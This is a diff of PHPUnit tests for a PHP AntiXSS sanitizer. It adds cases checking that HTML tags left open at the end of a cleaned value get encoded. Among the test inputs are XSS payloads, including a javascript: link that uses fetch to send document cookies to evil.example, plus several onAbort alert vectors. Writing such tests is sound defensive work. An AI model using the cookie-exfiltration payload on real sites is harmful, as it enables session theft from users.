@@ -401,7 +401,7 @@ final class XssTest extends \PHPUnit\Framework\TestCase
         $antiXss = new AntiXSS();
 
         $testArray = [
-            '<x 1=">" onxxx=1 onAbort="alert(\'foo\');" (text outside tag)' => '<x 1=">"  onAbort="alert&#40;\'foo\'&#41;;" (text outside tag)',
+            '<x 1=">" onxxx=1 onAbort="alert(\'foo\');" (text outside tag)' => '&lt;x 1=">"  onAbort="alert&#40;\'foo\'&#41;;" (text outside tag)',
         ];
 
         $antiXss->removeNeverAllowedOnEventsAfterwards(['onAbort']); // allow
@@ -415,7 +415,7 @@ final class XssTest extends \PHPUnit\Framework\TestCase
         // ---
 
         $testArray = [
-            '<x foo="+ - & ? ! ö ä ? `" 1=">" onxxx=1 onAbort="alert(\'foo\');" (text outside tag)' => '<x foo="+ - & ? ! ö ä ? `" 1=">"   (text outside tag)',
+            '<x foo="+ - & ? ! ö ä ? `" 1=">" onxxx=1 onAbort="alert(\'foo\');" (text outside tag)' => '&lt;x foo="+ - & ? ! ö ä ? `" 1=">"   (text outside tag)',
         ];
 
         foreach ($testArray as $before => $after) {
@@ -637,7 +637,7 @@ final class XssTest extends \PHPUnit\Framework\TestCase
         // ---
 
         $testArray = [
-            '<!-- <x 1=">" onxxx=1 onAbort="alert(\'foo\');" (text outside tag) -->' => '&lt;!-- <x 1=">"   (text outside tag) --&gt;',
+            '<!-- <x 1=">" onxxx=1 onAbort="alert(\'foo\');" (text outside tag) -->' => '&lt;!-- &lt;x 1=">"   (text outside tag) --&gt;',
         ];
         foreach ($testArray as $before => $after) {
             static::assertSame($after, $antiXss->xss_clean($before), 'testing: ' . $before);
@@ -1225,7 +1225,7 @@ org/xss.swf" AllowScriptAccess="always"&gt;&lt;/EMBED&gt;',
             '<x </onxxx=1 (closing tag)'    => '&lt;x &lt;/ (closing tag)',
             '<http://onxxx%3D1/ (URL)'      => '&lt;http:// (URL)',
             // Combo
-            '<x%2F1=">%22OnClick%3D1' => '<x/1=">"',
+            '<x%2F1=">%22OnClick%3D1' => '&lt;x/1=">"',
             // Location Based Payloads
             //
             // Location
@@ -4304,5 +4304,209 @@ nodeValue+outerHTML>/*click me', $str);
         $antiXss->removeEvilAttributes(['srcdoc']);
         static::assertSame('<b>" srcdoc="x', $antiXss->xss_clean('<b>" srcdoc="x'));
         static::assertFalse($antiXss->isXssFound());
+    }
+
+    /**
+     * A html-tag that is still open at the end of a cleaned value takes the next value of the page as its attributes,
+     * e.g. '<h1>' . $first . ' ' . $last . '</h1>' was one link with a "javascript:" href for the two values below.
+     */
+    public function testHtmlTagThatIsStillOpenAtTheEndIsEncoded()
+    {
+        $antiXss = new AntiXSS();
+        $profile = $antiXss->xss_clean([
+            'first' => '<a &gt;',
+            'last'  => 'href=&#106;avascript:fetch(`//evil.example/?c=`+document[`cookie`])>Alice</a> <i></i>',
+        ]);
+        static::assertSame('&lt;a &gt;', $profile['first']);
+        static::assertTrue($antiXss->isXssFound());
+
+        $testArray = [
+            // "&gt;", "%3E" or "+AD4-" is only a ">" in the decoded string, the browser does not close the tag there
+            '<a &gt;'            => '&lt;a &gt;',
+            '<a %3E'             => '&lt;a %3E',
+            '<a &#62;'           => '&lt;a &#62;',
+            '<a +AD4-'           => '&lt;a +AD4-',
+            '<b a=&gt;'          => '&lt;b a=&gt;',
+            '<b a=x/&gt;'        => '&lt;b a=x/&gt;',
+            '<b a = &gt;'        => '&lt;b a = &gt;',
+            '<B/&gt;'            => '&lt;B/&gt;',
+            '</a &gt;'           => '&lt;/a &gt;',
+            '<a &gt; title=\''   => '&lt;a &gt; title=\'',
+            '<i>x</i> <a &gt; y' => '<i>x</i> &lt;a &gt; y',
+            // a ">" inside of a quoted attribute value, that is never closed, does not close the tag
+            '<b title=">'                   => '&lt;b title=">',
+            '<b title=\'>'                  => '&lt;b title=\'>',
+            '</b title=">'                  => '&lt;/b title=">',
+            "<b title\n=\n'>"               => "&lt;b title\n=\n'>",
+            '<b/title=">'                   => '&lt;b/title=">',
+            '<b id="a"title=">'             => '&lt;b id="a"title=">',
+            '<b id=\'>\' title=">'          => '&lt;b id=\'>\' title=">',
+            '<area shape=default title=\'>' => '&lt;area shape=default title=\'>',
+            '<![if a="]><b title=">'        => '<![if a="]>&lt;b title=">',
+            // only the open tags are encoded: "<b>" and "</b>" have a ">", the two other tags have none
+            '<i>foo</i><p id="a" title=\'>foo <b>bar</b>' => '<i>foo</i>&lt;p id="a" title=\'>foo <b>bar</b>',
+            '<b title=\'><i title=">'                     => '&lt;b title=\'>&lt;i title=">',
+            // what a "<" means depends on the markup in front of it (e.g. the content of "<xmp>" is text, so that its
+            // quote does not open a value), also in front of this string: every possible tag is checked
+            '<xmp><i id=\'></xmp><b &gt; title=\'>'       => '<xmp><i id=\'></xmp>&lt;b &gt; title=\'>',
+            '<i id=\'></xmp><b &gt; title=\'>'            => '<i id=\'></xmp>&lt;b &gt; title=\'>',
+            '<noembed><i id="></noembed><b &gt; title=">' => '<noembed><i id="></noembed>&lt;b &gt; title=">',
+            '<b title=\'><i title=">\'>'                  => '<b title=\'>&lt;i title=">\'>',
+        ];
+
+        foreach ($testArray as $before => $after) {
+            $antiXss = new AntiXSS();
+
+            static::assertSame($after, $antiXss->xss_clean($before), 'testing: ' . $before);
+            static::assertTrue($antiXss->isXssFound(), 'testing: ' . $before);
+
+            // the result is stable
+            static::assertSame($after, $antiXss->xss_clean($after), 'testing: ' . $after);
+            static::assertFalse($antiXss->isXssFound(), 'testing: ' . $after);
+        }
+
+        // no false-positive for closed tags, for quotes that do not open a value and for text
+        $testArray = [
+            '<a &gt;>x</a>',
+            '<b title=">">x</b>',
+            '<b title=\'>\' class="x">x</b>',
+            '<b title=\'> it\'s <i>',
+            '<b title="\'">',
+            '<b title=a">',
+            '<b "x>',
+            '<b ="x>',
+            '<b a=>',
+            '<b a= >',
+            '<br/>',
+            '<p>"</p>',
+            '<i>5 &gt; 3</i>',
+            '<![if a="]><b title="">',
+            'a &gt; b',
+            'a < b &gt; c',
+            'a <3 b',
+            // INFO: a "<" as the last char is encoded, see "testLessThanAtTheEndIsEncoded()"
+            'a < ',
+        ];
+
+        foreach ($testArray as $noXss) {
+            $antiXss = new AntiXSS();
+
+            static::assertSame($noXss, $antiXss->xss_clean($noXss), 'testing: ' . $noXss);
+            static::assertFalse($antiXss->isXssFound(), 'testing: ' . $noXss);
+        }
+
+        // "addDoNotCloseHtmlTags()" is still respected
+        $antiXss = new AntiXSS();
+        $antiXss->addDoNotCloseHtmlTags(['b']);
+        static::assertSame('<b title=">', $antiXss->xss_clean('<b title=">'));
+        static::assertSame('&lt;i title=">', $antiXss->xss_clean('<i title=">'));
+
+        // only the returned string is checked, not the nested clean of an attribute value (its "%3E" is kept)
+        static::assertSame('<p title=\'&lt;b %3E\'>z</p>', (new AntiXSS())->xss_clean('<p title=\'<b %3E\'>z</p>'));
+    }
+
+    /**
+     * The open html-tags are found with the states of the HTML tokenizer, from every "<" or "</" + ASCII letter.
+     */
+    public function testEveryPossibleOpenHtmlTagIsFound()
+    {
+        $method = new \ReflectionMethod(AntiXSS::class, '_encode_open_html_tags');
+        $method->setAccessible(true);
+        $antiXss = new AntiXSS();
+
+        $testArray = [
+            // first char of the tag name: ASCII letters only, also the boundaries "A", "Z", "a", "z"
+            '<A '  => '&lt;A ',
+            '<Z '  => '&lt;Z ',
+            '<a '  => '&lt;a ',
+            '<z '  => '&lt;z ',
+            '<a'   => '&lt;a',
+            '</a ' => '&lt;/a ',
+            '</Z'  => '&lt;/Z',
+            '<@ '  => '<@ ',
+            '<[ '  => '<[ ',
+            '<` '  => '<` ',
+            '<{ '  => '<{ ',
+            '<1 '  => '<1 ',
+            '<ä '  => '<ä ',
+            '< a'  => '< a',
+            '</1 ' => '</1 ',
+            '</ a' => '</ a',
+            '</'   => '</',
+            '<'    => '<',
+            // the end of the tag name, "/" and whitespace between the attributes
+            '<b>'    => '<b>',
+            '<b/>'   => '<b/>',
+            '<b / >' => '<b / >',
+            '<b/'    => '&lt;b/',
+            '<b//'   => '&lt;b//',
+            '<b  '   => '&lt;b  ',
+            // attribute names (the first char can be "=") and missing values
+            '<b a=>'  => '<b a=>',
+            '<b a= >' => '<b a= >',
+            '<b =a>'  => '<b =a>',
+            '<b =">'  => '<b =">',
+            '<b /=">' => '<b /=">',
+            '<b a='   => '&lt;b a=',
+            '<b a ='  => '&lt;b a =',
+            '<b ==a'  => '&lt;b ==a',
+            // unquoted values end at whitespace or ">" (not at "/" or a quote)
+            '<b a=x/>'  => '<b a=x/>',
+            '<b a=x"y>' => '<b a=x"y>',
+            '<b a=x/ '  => '&lt;b a=x/ ',
+            // quoted values end at the same quote, a ">" is a part of the value
+            '<b a="">'           => '<b a="">',
+            '<b a=\'x"\'>'       => '<b a=\'x"\'>',
+            "<b\ta\n=\f'\r'>"    => "<b\ta\n=\f'\r'>",
+            '<b a=""/>'          => '<b a=""/>',
+            '<b a="x"=\'>'       => '<b a="x"=\'>',
+            '<b a="x>'           => '&lt;b a="x>',
+            '<b a=\'x>'          => '&lt;b a=\'x>',
+            "<b\ta\n=\f'\r>"     => "&lt;b\ta\n=\f'\r>",
+            '<b a = "'           => '&lt;b a = "',
+            '<b a=""'            => '&lt;b a=""',
+            '<b a=""b'           => '&lt;b a=""b',
+            '<b a="1"><i>x</i>'  => '<b a="1"><i>x</i>',
+            '<b a="1"><i>x</i'   => '<b a="1"><i>x&lt;/i',
+            // a start inside of an already scanned tag name has the same tag name end
+            '<b<b<b >' => '<b<b<b >',
+            '<b<b<b '  => '&lt;b&lt;b&lt;b ',
+            '<b</b >'  => '<b</b >',
+            '<b</b '   => '&lt;b&lt;/b ',
+            // a scan that reaches a position of an earlier scan has its result: closed ...
+            '<a <b <c >'                => '<a <b <c >',
+            '<a x=\'<b y="<c >" \'>'    => '<a x=\'<b y="<c >" \'>',
+            // ... or open
+            '<a <b <c '                 => '&lt;a &lt;b &lt;c ',
+            '<a <b <c >  <d <e '        => '<a <b <c >  &lt;d &lt;e ',
+            '<a x=\'<b y="<c >" \''     => '&lt;a x=\'&lt;b y="<c >" \'',
+            // the tags inside of an open tag can be closed and the other way around
+            '<a x=\'<b>\' <c y="'       => '&lt;a x=\'<b>\' &lt;c y="',
+            '<b a=\'><i title=">\'>'    => '<b a=\'>&lt;i title=">\'>',
+        ];
+
+        foreach ($testArray as $before => $after) {
+            static::assertSame($after, $method->invoke($antiXss, $before), 'testing: ' . $before);
+        }
+
+        // runtime: many tags with the same rest are scanned once (one scan per tag would be quadratic)
+        static::assertSame(\str_repeat('<b ', 100000) . '>', $method->invoke($antiXss, \str_repeat('<b ', 100000) . '>'));
+        static::assertSame(\str_repeat('&lt;b ', 100000), $method->invoke($antiXss, \str_repeat('<b ', 100000)));
+        static::assertSame(\str_repeat('<b', 100000) . '>', $method->invoke($antiXss, \str_repeat('<b', 100000) . '>'));
+        static::assertSame(\str_repeat('&lt;b', 100000), $method->invoke($antiXss, \str_repeat('<b', 100000)));
+
+        // scan budget: every "<b" starts a tag with the same unquoted value up to the ">", so all tags are closed ...
+        $input = \str_repeat('<b/a=', 10) . '>';
+        static::assertSame($input, $method->invoke($antiXss, $input));
+
+        // ... but if the budget is exceeded, every "<" from there on is encoded ("fail closed")
+        $input = \str_repeat('<b/a=', 20000) . '>';
+        $output = $method->invoke($antiXss, $input);
+        static::assertSame($input, \str_replace('&lt;', '<', $output));
+        static::assertSame(\str_repeat('&lt;b/a=', 19990) . '>', \substr($output, -(19990 * 8 + 1)));
+
+        // "addDoNotCloseHtmlTags()"
+        $antiXss->addDoNotCloseHtmlTags(['b', 'o:p']);
+        static::assertSame('<b &lt;i <o:p &lt;o:px </b &lt;bb', $method->invoke($antiXss, '<b <i <o:p <o:px </b <bb'));
     }
 }
